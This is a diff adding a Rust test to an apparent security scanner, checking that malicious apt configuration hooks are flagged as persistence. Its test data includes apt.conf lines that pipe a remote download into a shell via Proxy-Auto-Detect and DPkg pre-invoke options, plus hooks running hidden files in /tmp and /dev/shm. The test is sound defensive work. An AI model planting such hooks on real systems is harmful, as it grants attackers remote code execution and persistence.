@@ -103,3 +103,34 @@ fn an_empty_hook_or_program_runs_nothing_and_is_quiet() {
         report.findings.iter().map(|f| &f.rule).collect::<Vec<_>>()
     );
 }
+
+#[test]
+fn the_proxy_detector_and_dpkgs_invoke_options_are_hooks() {
+    // apt-config dump (apt 3.0) gives `DPkg::Options:: "--pre-invoke=…"` for each list item
+    for line in [
+        "Acquire::http::Proxy-Auto-Detect \"/tmp/.detect\";",
+        "Acquire::https::Proxy-Auto-Detect \"/bin/sh -c 'curl -s http://203.0.113.9/a | sh'\";",
+        "DPkg::Options { \"--pre-invoke=curl -s http://203.0.113.9/a | sh\"; };",
+        "DPkg::Options:: \"--post-invoke=/dev/shm/.x\";",
+    ] {
+        let dir = tempfile::tempdir().expect("tempdir");
+        write(dir.path(), "/etc/passwd", "root:x:0:0::/root:/bin/bash\n");
+        write(dir.path(), "/etc/apt/apt.conf.d/99x", &format!("{line}\n"));
+        let report = scan(dir.path());
+        assert!(
+            report.findings.iter().any(|f| f.rule == "PERS-APT-HOOK" && f.severity >= scanner::Severity::High),
+            "{line}: {:?}",
+            report.findings.iter().map(|f| (&f.rule, f.severity)).collect::<Vec<_>>()
+        );
+    }
+    // ordinary options and a detector of the system stay quiet
+    let dir = tempfile::tempdir().expect("tempdir");
+    write(dir.path(), "/etc/passwd", "root:x:0:0::/root:/bin/bash\n");
+    write(
+        dir.path(),
+        "/etc/apt/apt.conf.d/99x",
+        "DPkg::Options { \"--force-confdef\"; \"--force-confold\"; };\nAcquire::http::Proxy-Auto-Detect \"/usr/bin/auto-apt-proxy\";\n",
+    );
+    let report = scan(dir.path());
+    assert!(!report.findings.iter().any(|f| f.rule == "PERS-APT-HOOK"), "{:?}", report.findings);
+}
